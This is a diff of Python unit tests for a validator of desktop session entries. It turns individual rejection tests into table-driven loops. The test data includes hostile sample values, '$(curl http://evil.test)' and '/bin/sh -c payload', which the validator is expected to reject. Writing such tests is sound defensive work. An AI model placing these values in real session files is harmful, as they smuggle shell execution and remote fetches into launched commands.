@@ -91,17 +91,24 @@ class SessionEntryValidationTests(unittest.TestCase):
             "shell-unsafe",
         )
 
-    def test_unsafe_exec_shell_invocation_rejected(self):
-        self.reject(self.replace_exec("/bin/sh -c payload"), "shell-unsafe")
+    # One row per former sibling method; the label is that method's name.
+    RELATIVE_EXEC_ROWS_CASES = (
+        # label, pattern, value
+        ('test_unsafe_exec_shell_invocation_rejected', 'shell-unsafe', '/bin/sh -c payload'),
+        ('test_unsafe_exec_substitution_rejected', 'shell-unsafe', '$(curl http://evil.test)'),
+        ('test_relative_exec_rejected', 'absolute path', 'canopy-session'),
+    )
+
+    def test_relative_exec_rows(self):
+        for label, pattern, value in self.RELATIVE_EXEC_ROWS_CASES:
+            with self.subTest(label):
+                # The fixture is per-row: setUp() is what a method
+                # used to get from unittest, and the row mutates it.
+                self.setUp()
+                self.reject(self.replace_exec(value), pattern)
 
     def test_unsafe_exec_field_code_rejected(self):
         self.reject(self.replace_exec(f"{self.binary} %f"), "shell-unsafe")
-
-    def test_unsafe_exec_substitution_rejected(self):
-        self.reject(self.replace_exec("$(curl http://evil.test)"), "shell-unsafe")
-
-    def test_relative_exec_rejected(self):
-        self.reject(self.replace_exec("canopy-session"), "absolute path")
 
     def test_exec_parent_traversal_rejected(self):
         self.reject(
@@ -160,34 +167,40 @@ class SessionEntryValidationTests(unittest.TestCase):
         with self.assertRaisesRegex(SessionEntryError, "symlink"):
             validate_session_entry(self.entry)
 
-    def test_unknown_key_rejected(self):
-        self.reject(
-            self.valid_text() + "X-GNOME-Autostart=true\n",
-            "unsupported key",
-        )
+    # One row per former sibling method; the label is that method's name.
+    UNKNOWN_KEY_ROWS_CASES = (
+        # label, pattern, v1
+        ('test_unknown_key_rejected', 'unsupported key', 'X-GNOME-Autostart=true\n'),
+        ('test_duplicate_key_rejected', 'duplicate key', 'Name=Other\n'),
+        ('test_unsupported_group_rejected', 'unsupported group', '[Desktop Action Extra]\nExec=x\n'),
+    )
 
-    def test_duplicate_key_rejected(self):
-        self.reject(
-            self.valid_text() + "Name=Other\n",
-            "duplicate key",
-        )
+    def test_unknown_key_rows(self):
+        for label, pattern, v1 in self.UNKNOWN_KEY_ROWS_CASES:
+            with self.subTest(label):
+                # The fixture is per-row: setUp() is what a method
+                # used to get from unittest, and the row mutates it.
+                self.setUp()
+                self.reject(self.valid_text() + v1, pattern)
 
     def test_missing_required_key_rejected(self):
         text = self.valid_text().replace("Name=Canopy Classic\n", "")
         self.reject(text, "missing required key")
 
-    def test_wrong_type_rejected(self):
-        self.reject(
-            self.valid_text().replace("Type=Application", "Type=Compositor"),
-            "unsupported session entry Type",
-        )
+    # One row per former sibling method; the label is that method's name.
+    WRONG_TYPE_ROWS_CASES = (
+        # label, pattern, v1, v2
+        ('test_wrong_type_rejected', 'unsupported session entry Type', 'Type=Application', 'Type=Compositor'),
+        ('test_control_char_in_name_rejected', 'clean string', 'Name=Canopy Classic', 'Name=Canopy\x01Classic'),
+    )
 
-    def test_control_char_in_name_rejected(self):
-        self.reject(
-            self.valid_text().replace("Name=Canopy Classic",
-                                      "Name=Canopy\x01Classic"),
-            "clean string",
-        )
+    def test_wrong_type_rows(self):
+        for label, pattern, v1, v2 in self.WRONG_TYPE_ROWS_CASES:
+            with self.subTest(label):
+                # The fixture is per-row: setUp() is what a method
+                # used to get from unittest, and the row mutates it.
+                self.setUp()
+                self.reject(self.valid_text().replace(v1, v2), pattern)
 
     def test_oversize_entry_rejected(self):
         self.entry.write_bytes(b" " * (MAX_ENTRY_BYTES + 1))
@@ -198,12 +211,6 @@ class SessionEntryValidationTests(unittest.TestCase):
         text = "# a comment\n\n" + self.valid_text() + "\n# trailing\n"
         self.write_entry(text)
         self.assertEqual(validate_session_entry(self.entry).name, "Canopy Classic")
-
-    def test_unsupported_group_rejected(self):
-        self.reject(
-            self.valid_text() + "[Desktop Action Extra]\nExec=x\n",
-            "unsupported group",
-        )
 
     def test_scan_reports_problems_and_keeps_valid_entries(self):
         bad = self.dir / "broken.desktop"
